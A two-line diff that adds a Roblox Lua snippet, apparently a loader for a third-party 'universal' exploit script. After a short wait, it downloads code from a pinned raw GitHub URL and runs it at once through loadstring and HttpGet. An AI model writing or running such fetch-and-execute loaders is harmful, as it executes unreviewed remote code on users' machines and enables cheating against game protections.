@@ -1,0 +1,2 @@
+wait("5.0")
+loadstring(game:HttpGet("https://raw.githubusercontent.com/itzmeJ56L/itzJ56-script-universal-script-/8d83da9f1de2dc530c7ab8fb6f8008d5762444d2/Universal%20script%20BY%20itzJ56"))()
